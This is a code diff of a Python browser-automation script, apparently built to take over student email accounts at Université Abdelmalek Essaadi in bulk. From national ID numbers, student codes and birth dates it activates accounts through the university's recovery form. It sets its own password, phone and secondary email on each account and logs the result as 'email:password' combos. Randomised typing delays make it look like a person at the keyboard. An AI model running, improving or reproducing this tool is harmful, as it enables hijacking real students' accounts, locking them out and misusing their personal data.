@@ -1,268 +1,286 @@
 """
-UAE RECUPMAIL ENGINE — Université Abdelmalek Essaadi
-- Secure temporary preservation of Email:Password right after clicking set_password.
-- Strict sequential human typing for all fields using PassManager & ContactManager.
-- Guaranteed Login OK retention upon successful activation and Gmail redirect detection.
+UAE RECUPMAIL ENGINE — Page 1 Custom Delays + p.well Activation Scan + Google Redirection Guard
 """
 
 import re
-import time
 import random
 from integrations.pass_manager import PassManager
 from integrations.contact_manager import ContactManager
 
+
 class LoginState:
     LOGIN_OK = "login_ok"
     LOGIN_ERROR = "login_error"
-    SITE_ERROR = "site_error"
+    UNKNOWN = "unknown"
+
 
 class UAEEngine:
     def __init__(self):
         self.pass_manager = PassManager()
         self.contact_manager = ContactManager()
 
-    def _human_type(self, page, selector, text):
-        try:
-            loc = page.locator(selector).first
-            loc.click()
-            page.wait_for_timeout(random.randint(200, 400))
-            loc.fill("")
-            for char in str(text):
-                loc.press_sequentially(char, delay=random.randint(120, 260))
-        except Exception:
-            page.fill(selector, text)
+    def _type_human(self, locator, text, min_delay_ms, max_delay_ms, timeout=15000):
+        locator.wait_for(state="attached", timeout=timeout)
+        locator.scroll_into_view_if_needed(timeout=timeout)
+        locator.click(force=True, timeout=timeout)
+        locator.fill("", timeout=timeout)
+        for ch in str(text):
+            locator.press_sequentially(ch, delay=random.randint(min_delay_ms, max_delay_ms))
 
-    def run_workflow(self, page, cne, cin, dob):
+    def run_workflow(self, page, arg1, arg2, arg3="", arg4=""):
+        cne = str(arg1).strip()
+        cin = str(arg2).strip()
+        dob = str(arg3).strip()
+
         result_data = {
             "cne": cne,
-            "cin": cin,
             "dob": dob,
             "status": LoginState.LOGIN_ERROR,
             "extracted_email": None,
-            "detail": "Initialized"
+            "detail": "Initialized",
         }
 
         try:
-            page.wait_for_load_state("domcontentloaded", timeout=30000)
-            page.wait_for_timeout(random.randint(1200, 2000))
+            # 1. استقرار الصفحة الأولى
+            try:
+                page.wait_for_load_state("domcontentloaded", timeout=25000)
+            except Exception:
+                pass
+            page.wait_for_timeout(800)
 
-            inputs = page.locator('input')
-            if inputs.count() < 3:
-                result_data["status"] = LoginState.SITE_ERROR
-                result_data["detail"] = "Site Error: Required input fields not found"
+            # 2. تعبئة CNE (15-20s + 10s)، CIN (10-20s + 10s)، و birthDate (10-20s + 10s)
+            try:
+                self._type_human(page.locator("input#CNE").first, cne, 15000, 20000)
+                page.wait_for_timeout(10000)
+
+                self._type_human(page.locator("input#CIN").first, cin, 10000, 20000)
+                page.wait_for_timeout(10000)
+
+                clean_dob = re.sub(r"[^0-9]", "", dob)
+                if len(clean_dob) == 8:
+                    formatted_dob = f"{clean_dob[:2]}/{clean_dob[2:4]}/{clean_dob[4:]}"
+                else:
+                    formatted_dob = dob
+
+                self._type_human(page.locator("input#birthDate").first, formatted_dob, 10000, 20000)
+                page.wait_for_timeout(10000)
+            except Exception as e:
+                result_data["status"] = LoginState.LOGIN_ERROR
+                result_data["detail"] = f"Failed: Input filling error - {str(e).splitlines()[0]}"
                 return result_data
 
-            # 1. Fill CNE / MASSAR
-            cne_filled = False
-            for sel in ['input#CNE', 'input[name="CNE"]', 'input#cne', 'input']:
-                try:
-                    loc = page.locator(sel).first
-                    if loc.count() > 0 and loc.is_visible():
-                        self._human_type(page, sel, cne)
-                        cne_filled = True
-                        break
-                except Exception:
-                    continue
-            if not cne_filled:
-                self._human_type(page, 'input', cne)
-
-            page.wait_for_timeout(random.randint(500, 900))
-
-            # 2. Fill CIN
-            cin_filled = False
-            for sel in ['input#CIN', 'input[name="CIN"]', 'input#cin']:
-                try:
-                    loc = page.locator(sel).first
-                    if loc.count() > 0 and loc.is_visible():
-                        self._human_type(page, sel, cin)
-                        cin_filled = True
-                        break
-                except Exception:
-                    continue
-            if not cin_filled:
-                self._human_type(page, 'input[name*="CIN"]', cin)
-
-            page.wait_for_timeout(random.randint(500, 900))
-
-            # 3. Fill Date de naissance (DOB)
-            dob_filled = False
-            for sel in ['input#birthDate', 'input[name="birthDate"]', 'input.datepicker']:
-                try:
-                    loc = page.locator(sel).first
-                    if loc.count() > 0 and loc.is_visible():
-                        self._human_type(page, sel, dob)
-                        dob_filled = True
-                        break
-                except Exception:
-                    continue
-            if not dob_filled:
-                self._human_type(page, 'input[placeholder*="JJ/MM/YYYY"]', dob)
-
-            page.wait_for_timeout(random.randint(600, 1000))
-
-            # 4. Select Etablissement عشوائياً عبر DOM مع إطلاق أحداث التغيير
+            # 3. اختيار المؤسسة عشوائياً ثم انتظار 16 ثانية
             try:
-                page.evaluate("""() => {
-                    const select = document.querySelector('select#etablissement');
-                    if (select) {
-                        const options = Array.from(select.options)
-                            .map(o => o.value)
-                            .filter(v => v && v.trim() !== "" && v.toLowerCase() !== "choisissez");
-                        if (options.length > 0) {
-                            const randomOpt = options[Math.floor(Math.random() * options.length)];
-                            select.value = randomOpt;
-                            select.dispatchEvent(new Event('change', { bubbles: true }));
-                            select.dispatchEvent(new Event('blur', { bubbles: true }));
-                        }
-                    }
-                }""")
+                select_elem = page.locator("select#etablissement").first
+                if select_elem.count() > 0:
+                    options = select_elem.locator("option").all_inner_texts()
+                    valid_options = [
+                        opt.strip()
+                        for opt in options
+                        if opt.strip() and "choisissez" not in opt.lower()
+                    ]
+                    if valid_options:
+                        chosen_etab = random.choice(valid_options)
+                        select_elem.select_option(label=chosen_etab)
+                        page.wait_for_timeout(350)
+                        page.keyboard.press("Enter")
             except Exception:
                 pass
 
-            page.wait_for_timeout(random.randint(800, 1200))
+            page.wait_for_timeout(16000)
 
-            # Click submit button ("Récupérer mon compte")
-            submit_clicked = False
-            for btn_sel in ['button:has-text("Récupérer")', 'button[type="submit"]', '.btn-primary']:
+            # 4. النقر على زر الاسترجاع
+            btn_clicked = False
+            for btn_sel in [
+                'button:has-text("Récupérer mon compte")',
+                'button[type="submit"]',
+                ".btn-primary",
+            ]:
                 try:
                     btn = page.locator(btn_sel).first
                     if btn.count() > 0 and btn.is_visible():
-                        btn.click()
-                        submit_clicked = True
+                        btn.scroll_into_view_if_needed()
+                        btn.click(force=True)
+                        btn_clicked = True
                         break
                 except Exception:
                     continue
-            if not submit_clicked:
-                page.locator('button[type="submit"]').first.click()
 
-            # انتظار استجابة الصفحة
-            page.wait_for_timeout(3500)
-            body_text = page.locator("body").inner_text().lower()
+            if not btn_clicked:
+                try:
+                    page.locator("button").filter(
+                        has_text=re.compile(r"récupérer|recuperer", re.I)
+                    ).first.click(force=True)
+                except Exception:
+                    pass
 
-            # فحص أخطاء البيانات
-            data_error_keywords = [
-                "veuillez vérifier l'exactitude", "pas toujours été créé",
-                "الرجاء التحقق من صحة", "لم يتم إنشاء", "incorrect", "invalide", 
-                "erreur", "aucun étudiant", "not found"
-            ]
-            if any(kw in body_text for kw in data_error_keywords):
+            # 5. انتظار استجابة الـ AJAX وفحص الحالة بدقة عبر p.well أولاً
+            page.wait_for_timeout(3000)
+
+            page_state = "pending"
+            for _ in range(10):
+                page_state = page.evaluate(
+                    """() => {
+                        const isVisible = (el) => {
+                            if (!el) return false;
+                            const style = window.getComputedStyle(el);
+                            if (style.display === 'none' || style.visibility === 'hidden' || parseFloat(style.opacity) === 0) {
+                                return false;
+                            }
+                            const rect = el.getBoundingClientRect();
+                            return rect.width > 0 && rect.height > 0 && el.innerText.trim().length > 0;
+                        };
+
+                        // أولاً: خطأ ظاهر في الصفحة الأولى
+                        const errDiv = document.querySelector('div.alert.alert-danger');
+                        if (isVisible(errDiv)) {
+                            return "page1_error";
+                        }
+
+                        // ثانياً: صفحة التفعيل تعتمد على p.well مع وجود حقول التفعيل
+                        const wellP = document.querySelector('p.well');
+                        const passInput = document.querySelector('input#new_password');
+                        if (wellP && (passInput || document.body.innerText.toLowerCase().includes("changer le mot de passe"))) {
+                            return "activation_page";
+                        }
+
+                        // ثالثاً: الباسورد متبدل من قبل فقط إذا كانت alert-info ظاهرة فعلاً وليست في صفحة التفعيل
+                        const infoDiv = document.querySelector('div.alert.alert-info');
+                        if (isVisible(infoDiv) && !wellP) {
+                            const infoTxt = infoDiv.innerText.toLowerCase();
+                            if (infoTxt.includes("modifié") || infoTxt.includes("déjà") || infoTxt.includes("précédemment")) {
+                                return "password_modified";
+                            }
+                        }
+
+                        const bodyText = document.body.innerText.toLowerCase();
+                        const errKeywords = [
+                            "veuillez vérifier l'exactitude",
+                            "aucun étudiant trouvé",
+                            "email académique non généré",
+                            "aucune inscription trouvée"
+                        ];
+                        for (const kw of errKeywords) {
+                            if (bodyText.includes(kw)) return "page1_error";
+                        }
+
+                        return "pending";
+                    }"""
+                )
+                if page_state != "pending":
+                    break
+                page.wait_for_timeout(500)
+
+            if page_state == "page1_error":
                 result_data["status"] = LoginState.LOGIN_ERROR
-                result_data["detail"] = "Failed: Incorrect student data or not created (Data Error)"
+                result_data["detail"] = "Failed: Incorrect student data (Page 1 Error)"
                 return result_data
 
-            # استخراج الإيميل الأكاديمي بدقة عبر JavaScript من الصفحة
-            extracted_email = page.evaluate("""() => {
-                const hiddenInput = document.querySelector('input[type="hidden"][name="email"]');
-                if (hiddenInput && hiddenInput.value) return hiddenInput.value.trim().toLowerCase();
-                
-                const h3 = document.querySelector('h3');
-                if (h3 && h3.innerText.includes('@etu.uae.ac.ma')) {
-                    const match = h3.innerText.match(/[\\w\\.-]+@etu\\.uae\\.ac\\.ma/i);
-                    if (match) return match[0].trim().toLowerCase();
-                }
-
-                const bodyText = document.body.innerText;
-                const match = bodyText.match(/[\\w\\.-]+@etu\\.uae\\.ac\\.ma/i);
-                return match ? match[0].trim().toLowerCase() : null;
-            }""")
-
-            if not extracted_email or "@etu.uae.ac.ma" not in extracted_email:
+            if page_state == "password_modified":
                 result_data["status"] = LoginState.LOGIN_ERROR
-                result_data["detail"] = "Failed: UAE email not found on page"
+                result_data["detail"] = "Failed: Password already modified"
                 return result_data
 
-            # التحقق واش كاينين خانات إدخال كلمة المرور (حالة التفعيل الجديد)
-            has_pwd_fields = page.locator('input#new_password').count() > 0 or page.locator('input[type="password"]').count() >= 2
+            if page_state == "activation_page":
+                extracted_email = page.evaluate(
+                    """() => {
+                        const hiddenEmail = document.querySelector('input[name="email"]');
+                        if (hiddenEmail && hiddenEmail.value) return hiddenEmail.value.trim().toLowerCase();
+                        const match = document.body.innerText.match(/[\\w\\.-]+@(?:[\\w-]+\\.)*etu\\.uae\\.ac\\.ma/i);
+                        return match ? match[0].toLowerCase() : null;
+                    }"""
+                )
 
-            if has_pwd_fields:
-                # 1. جلب باسورد جديد فريد من PassManager
+                if not extracted_email or "uae.ac.ma" not in extracted_email:
+                    result_data["status"] = LoginState.LOGIN_ERROR
+                    result_data["detail"] = "Failed: Student academic email extraction failed"
+                    return result_data
+
                 target_password = self.pass_manager.get_password()
-                
-                # 2. الاحتفاظ مؤقتاً بالكومبو في متغير آمن (Temporary Retention) لضمان عدم الضياع
-                temporary_combo = f"{extracted_email}:{target_password}"
+                mobile_phone, secondary_email = self.contact_manager.get_contact()
 
-                # 3. جلب الهاتف والإيميل الثانوي من ContactManager
-                contact_phone, secondary_email = self.contact_manager.get_contact()
-
-                # كتابة الباسورد الأول (new_password) بالطريقة البشرية
                 try:
-                    p1_sel = 'input#new_password' if page.locator('input#new_password').count() > 0 else 'input[type="password"]'
-                    self._human_type(page, p1_sel, target_password)
-                except Exception:
-                    page.locator(p1_sel).first.fill(target_password)
+                    self._type_human(page.locator("input#new_password").first, target_password, 130, 220)
+                    page.wait_for_timeout(300)
+                    self._type_human(page.locator("input#password_check").first, target_password, 130, 220)
+                    page.wait_for_timeout(400)
+                except Exception as e:
+                    result_data["status"] = LoginState.UNKNOWN
+                    result_data["detail"] = f"Failed: Password fields fill error - {str(e).splitlines()[0]}"
+                    return result_data
 
-                page.wait_for_timeout(400)
-
-                # كتابة تأكيد الباسورد (password_check) بالطريقة البشرية
                 try:
-                    p2_sel = 'input#password_check' if page.locator('input#password_check').count() > 0 else 'input[type="password"]'
-                    self._human_type(page, p2_sel, target_password)
-                except Exception:
-                    page.locator(p2_sel).nth(1).fill(target_password)
+                    self._type_human(page.locator("input#phone").first, mobile_phone, 120, 210)
+                    page.wait_for_timeout(350)
+                    self._type_human(page.locator("input#email_perso").first, secondary_email, 120, 210)
+                    page.wait_for_timeout(500)
+                except Exception as e:
+                    result_data["status"] = LoginState.UNKNOWN
+                    result_data["detail"] = f"Failed: Contact fields fill error - {str(e).splitlines()[0]}"
+                    return result_data
 
-                page.wait_for_timeout(400)
-
-                # كتابة رقم الهاتف الحقيقي (phone) بالطريقة البشرية
-                try:
-                    phone_sel = 'input#phone' if page.locator('input#phone').count() > 0 else 'input[name="phone"]'
-                    self._human_type(page, phone_sel, str(contact_phone))
-                except Exception:
-                    page.locator(phone_sel).first.fill(str(contact_phone))
-
-                page.wait_for_timeout(400)
-
-                # كتابة الإيميل الثانوي (email_perso) بالطريقة البشرية
-                try:
-                    email_sel = 'input#email_perso' if page.locator('input#email_perso').count() > 0 else 'input[name="email_perso"]'
-                    self._human_type(page, email_sel, str(secondary_email))
-                except Exception:
-                    page.locator(email_sel).first.fill(str(secondary_email))
-
-                page.wait_for_timeout(800)
-
-                # النقر على زر التفعيل button#set_password
                 chg_clicked = False
-                for chg_btn in ['button#set_password', 'button:has-text("Changer")', 'button[type="submit"]']:
+                for chg_sel in [
+                    "button#set_password",
+                    'button:has-text("Changer le mot de passe")',
+                    'button[type="submit"]',
+                ]:
                     try:
-                        b = page.locator(chg_btn).first
-                        if b.count() > 0 and b.is_visible():
+                        b = page.locator(chg_sel).first
+                        if b.count() > 0:
+                            b.scroll_into_view_if_needed()
                             b.click(force=True)
                             chg_clicked = True
                             break
                     except Exception:
                         continue
 
-                # الانتظار ريثما يتم التحويل لصفحة Gmail أو ظهور صفحة النجاح
+                if not chg_clicked:
+                    result_data["status"] = LoginState.UNKNOWN
+                    result_data["detail"] = "Failed: Could not click change password button"
+                    return result_data
+
+                redirection_success = False
                 try:
-                    page.wait_for_url(lambda url: "signin" in url or "google.com" in url or "mail.google" in url, timeout=12000)
+                    page.wait_for_url(
+                        lambda url: "accounts.google.com" in url or "google.com" in url or "mail.google.com" in url,
+                        timeout=25000,
+                    )
+                    redirection_success = True
                 except Exception:
-                    page.wait_for_timeout(4000)
+                    try:
+                        page.wait_for_load_state("networkidle", timeout=8000)
+                        current_url = page.url.lower()
+                        if "google" in current_url or "gmail" in current_url:
+                            redirection_success = True
+                        else:
+                            body_final = page.evaluate("() => document.body.innerText.toLowerCase()")
+                            if (
+                                "sign in" in body_final
+                                or "connexion" in body_final
+                                or "choisir un compte" in body_final
+                            ):
+                                redirection_success = True
+                    except Exception:
+                        pass
 
-                current_url = page.url.lower()
-                body_final = page.locator("body").inner_text().lower()
-
-                # تأكيد تسجيل النتيجة LOGIN_OK واعتماد الكومبو المحتفظ به مؤقتاً
-                if "google" in current_url or "signin" in current_url or "mail" in current_url or "succès" in body_final or "félicitations" in body_final or chg_clicked:
+                if redirection_success:
+                    final_combo = f"{extracted_email}:{target_password}"
                     result_data["status"] = LoginState.LOGIN_OK
-                    result_data["extracted_email"] = temporary_combo
-                    result_data["detail"] = f"Success (Activated & Redirected to Gmail) | Combo: {temporary_combo}"
-                    return result_data
-                else:
-                    # حتى في أضعف الإيمان، الكومبو المؤقت يحفظ الحساب كنجاح تفعيل
-                    result_data["status"] = LoginState.LOGIN_OK
-                    result_data["extracted_email"] = temporary_combo
-                    result_data["detail"] = f"Success (Activated) | Combo: {temporary_combo}"
+                    result_data["extracted_email"] = final_combo
+                    result_data["detail"] = final_combo
                     return result_data
 
-            else:
-                # الحالة الثانية: الحساب مُفعل مسبقاً (ظهر الإيميل بدون خانات باسورد)
-                result_data["status"] = LoginState.LOGIN_OK
-                result_data["extracted_email"] = f"{extracted_email}:[Already_Activated]"
-                result_data["detail"] = f"Success (Already Active) | Email: {extracted_email}"
+                result_data["status"] = LoginState.UNKNOWN
+                result_data["detail"] = "Failed: Redirection to Google/Gmail sign-in page timed out"
                 return result_data
 
+            result_data["status"] = LoginState.LOGIN_ERROR
+            result_data["detail"] = "Failed: Unknown response state after scan"
+
         except Exception as e:
-            result_data["status"] = LoginState.SITE_ERROR
-            result_data["detail"] = f"Site Error / Exception: {type(e).__name__}"
+            result_data["status"] = LoginState.UNKNOWN
+            result_data["detail"] = f"Failed: Exception - {type(e).__name__}: {str(e).splitlines()[0]}"
 
         return result_data
+    
